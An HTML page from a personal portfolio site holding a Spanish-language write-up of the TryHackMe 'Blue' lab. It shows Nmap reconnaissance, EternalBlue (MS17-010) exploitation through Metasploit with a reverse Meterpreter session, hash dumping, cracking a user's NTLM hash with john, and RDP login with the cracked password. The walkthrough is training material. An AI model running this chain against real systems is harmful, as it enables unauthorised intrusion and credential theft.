@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Blue - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Blue - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Blue - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      14/03/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          SMB
+        </span>
+      
+        <span class="badge bg-secondary">
+          Windows
+        </span>
+      
+        <span class="badge bg-secondary">
+          MS17-010
+        </span>
+      
+        <span class="badge bg-secondary">
+          EternalBlue
+        </span>
+      
+        <span class="badge bg-secondary">
+          RCE
+        </span>
+      
+        <span class="badge bg-secondary">
+          Metasploit
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-blue/blue_logo.png" alt="Logo Máquina Blue" /></p>
+
+<p>Para resolver Blue realizamos un reconocimiento inicial para identificar los servicios expuestos, detectando SMB en el puerto 445 de un sistema Windows. Tras confirmar que el host es vulnerable a EternalBlue, utilizamos Metasploit Framework para explotar la vulnerabilidad y obtener acceso al sistema con privilegios <strong><em>NT AUTHORITY\SYSTEM</em></strong>. Con este acceso realizamos tareas de post-explotación para extraer los hashes de los usuarios y recuperar las credenciales del usuario <strong><em>Jon</em></strong>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sV</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos, el más destacable es el puerto 445.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos, vamos a indagar más sobre el puerto 445, ya que es la vía más probable para comprometer la máquina. Para ello, con Nmap ejecutamos una serie de scripts con las categorías <strong><em>“vuln”</em></strong> y <strong><em>“safe”</em></strong>, para que nos reporte si hay una vulnerabilidad típica.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p</span> 445 <span class="nt">--script</span> <span class="s2">"vuln and safe"</span> <span class="nt">--min-rate</span> 5000 &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/scanVulns.png" alt="Escaneo vulnerabilidades Nmap" /></p>
+
+<p>Al lanzar los diferentes scripts de Nmap, nos ha reportado que es vulnerable a la vulnerabilidad <strong><em>MS17-010</em></strong> que permite <strong><em>Remote Code Execution (RCE)</em></strong> a través del servicio SMBv1. Investigando esta vulnerabilidad, es conocida como <strong><em>EternalBlue</em></strong> y se aprovecha del servicio SMBv1 de Windows, protocolo utilizado por sistemas Windows para compartir archivos, impresoras y otros recursos dentro de una red.</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Para explotar dicha vulnerabilidad, vamos a utilizar Metasploit, ya que con esta herramienta va a ser sencilla de vulnerarla y entablarnos una sesión Meterpreter a nuestra máquina atacante.</p>
+
+<p>Primero abrimos la herramienta Metasploit.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>msfconsole
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/metasploit.png" alt="Metasploit" /></p>
+
+<p>Seleccionamos el módulo llamado <code class="language-plaintext highlighter-rouge">"exploit/windows/smb/ms17_010_eternalblue"</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>search <span class="nb">type</span>:exploit ms17-010
+
+use 0
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/metasploitSearch.png" alt="Metasploit Search" /></p>
+
+<p>Este es el módulo que nos permite entablar una sesión Meterpreter explotando dicha vulnerabilidad (EternalBlue). Para ello, hay que configurar las opciones del módulo para que funcione correctamente.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">set </span>RHOSTS &lt;IP Victima&gt;
+<span class="nb">set </span>LHOST &lt;IP atacante&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/metasploitModuleOptions.png" alt="Metasploit Search" /></p>
+
+<p>Para que funcione correctamente, debereis de indicar vuestras IPs tanto de la máquina víctima como de vuestra máquina atacante. Deberia de tener una configuración parecida a esta.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>options
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/metasploitModule.png" alt="Metasploit Module" /></p>
+
+<p>Una vez ya configurado, solo debemos de lanzar el exploit de Metasploit y nos debería establecer dicha sesión Meterpreter.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/metasploitExplotation.png" alt="Metasploit Explotation" /></p>
+
+<p>Como podemos ver, se ha establecido dicha sesión Meterpreter desde la máquina víctima hacia nuestra máquina atacante. Si hacemos un <code class="language-plaintext highlighter-rouge">getuid</code>, podemos ver que ya tenemos permisos de Administrador, ya que somos el usuario <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>getuid
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/meterpreterInfoUser.png" alt="Meterpreter Information User" /></p>
+
+<p>Al ser el usuario <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>, podemos ejecutar o realizar cualquier acción en la máquina víctima.</p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos permisos de Administrador, mediante la sesión Meterpreter proporcionada por Metasploit, podemos obtener los hashes de los usuarios de la máquina víctima.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>hashdump
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/meterpreterHashes.png" alt="Meterpreter Hashes Users" /></p>
+
+<p>Con el anterior comando, nos ha reportado tres usuarios diferentes. Los usuarios <code class="language-plaintext highlighter-rouge">Administrator</code> y <code class="language-plaintext highlighter-rouge">Guest</code> presentan hashes vacíos o no crackeables, mientras que el hash del usuario <code class="language-plaintext highlighter-rouge">Jon</code> sí pudo ser crackeado. Para ello, obtenemos la parte del hash que nos proporciona la contraseña (<code class="language-plaintext highlighter-rouge">ffb43f0de35be4d9917ac0cc8ad57f8d</code>) y con la herramienta <code class="language-plaintext highlighter-rouge">john</code> podemos crackear el hash NTLM mediante el diccionario de contraseñas llamado <code class="language-plaintext highlighter-rouge">rockyou.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>john <span class="nt">-w</span><span class="o">=</span>/usr/share/wordlists/rockyou.txt hashJon <span class="nt">--format</span><span class="o">=</span>NT
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/hashJonCracked.png" alt="Meterpreter Hashes Users" /></p>
+
+<p>La contraseña para el usuario Jon es: <strong><em>alqfna22</em></strong></p>
+
+<p>Ahora que tenemos la contraseña de <strong><em>Jon</em></strong>, podemos probar a establecer una conexión mediante el protocolo RDP (Remote Desktop Protocol).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>rdesktop <span class="nt">-u</span> Jon <span class="nt">-p</span> alqfna22 &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-blue/rdpConnection.png" alt="Meterpreter Hashes Users" /></p>
+
+<p>Este comando abre una sesión de escritorio remoto con la máquina víctima utilizando el protocolo <strong><em>RDP</em></strong>.</p>
+
+<p><img src="/assets/images/thm-writeup-blue/rdpScreenConnection.png" alt="Meterpreter Hashes Users" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se identificó el servicio SMB expuesto durante la fase de reconocimiento. Tras enumerarlo, se confirmó que el sistema era vulnerable a la vulnerabilidad <strong><em>MS17-010 (EternalBlue)</em></strong>. Utilizando <strong><em>Metasploit</em></strong> se explotó esta vulnerabilidad para obtener acceso con privilegios <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code> y, posteriormente, se extrajeron los hashes de los usuarios para recuperar las credenciales del usuario <code class="language-plaintext highlighter-rouge">Jon</code> y acceder al sistema mediante <strong><em>RDP</em></strong>.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
